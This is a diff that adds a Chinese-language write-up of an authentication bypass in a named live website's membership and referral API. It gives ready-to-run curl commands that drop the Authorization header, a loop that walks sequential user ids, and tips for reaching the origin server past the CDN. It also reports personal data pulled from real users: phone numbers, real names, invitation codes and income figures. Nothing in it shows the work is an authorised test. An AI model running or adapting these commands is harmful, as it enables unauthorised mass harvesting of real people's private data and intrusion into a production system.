@@ -1,0 +1,46 @@
+## 入口与原理
+- 目标：https://www.d58w7h4zsjdj.cyou （自研会员/分销系统，DRF 风格 JSON API）
+- 端点：GET /api/v1/user/detail/{id}/getPromotions/
+- 根因：鉴权中间件对“请求未携带 Authorization 头”的分支不做任何校验（直接放行到视图），
+  只有头存在时才解析 JWT 并在失败时返回 401。⇒ 攻击者删掉头即可匿名访问全部“已登录”视图。
+
+## 复现（零凭据）
+```bash
+H='https://www.d58w7h4zsjdj.cyou'
+UA='Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/131.0.0.0 Safari/537.36'
+
+# 0) 基线：不存在的 API 路径应为 JSON 404
+curl -sk --noproxy '*' -A "$UA" -o /dev/null -w '%{http_code} %{size_download}\n' \
+  "$H/api/v1/zzz-nonexistent/"
+
+# 1) 主判据：无 Cookie / 无 Authorization
+curl -sk --noproxy '*' -A "$UA" -D r8.hdr "$H/api/v1/user/detail/8/getPromotions/" -o r8.json
+python3 -m json.tool r8.json | head -80
+
+# 2) 反向对照：任意非法 Bearer ⇒ 401
+curl -sk --noproxy '*' -A "$UA" -o /dev/null -w '%{http_code} %{size_download}\n' \
+  -H 'Authorization: Bearer invalid-token' "$H/api/v1/user/detail/8/getPromotions/"
+
+# 3) 遍历：自增 id + 分页
+for i in 1 8 100; do
+  curl -sk --noproxy '*' -A "$UA" \
+    "$H/api/v1/user/detail/$i/getPromotions/?page=1&page_size=50" -o "team_$i.json"
+done
+```
+
+## 实测回显要点
+- id=8：team_income = 435,610,000（三级团队收益），含下级 phone_number / real_name /
+  invitation_code / supervisor_invitation_code / gift_equity / gift_balance / income
+- id=1：团队总数 1050，分页可继续拉全量下级 PII
+- 带任意非法 Bearer：401；不带头：200 —— 两态差异即“鉴权整段跳过”的铁证
+- 源站复核：206.119.102.60 + Host: 6yfi039f4jwy.store，响应字节完全一致
+
+## 判定标准
+1. 无认证头返回 200 且 body 为业务 JSON（非登录页/非 SPA HTML）；
+2. 补一个格式合法但签名非法的 Bearer 后返回 401；
+3. 换第二个 id 仍能读到不同用户的数据（排除“该 id 是公共配置”）。
+
+## 常见坑
+- 走平台 mitm 代理会改写/缓存响应 ⇒ 一律 --noproxy '*'；
+- 所有 vhost 同源时用 --resolve 打源站复核，避免 CDN 缓存或边缘鉴权掩盖真实行为；
+- 结尾漏斜杠触发 301 → SPA 首页，别误判“路由不存在”。
